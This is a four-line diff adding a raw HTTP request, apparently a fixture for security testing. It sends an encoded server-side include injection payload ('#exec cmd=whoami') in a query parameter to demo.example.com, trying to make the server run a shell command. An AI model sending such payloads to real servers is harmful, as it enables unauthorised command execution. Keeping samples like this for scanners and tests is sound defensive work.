@@ -1,0 +1,4 @@
+GET /a?cmd=\u003C!--%20%23exec%20cmd%3D\u0022whoami\u0022%20--\u003E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
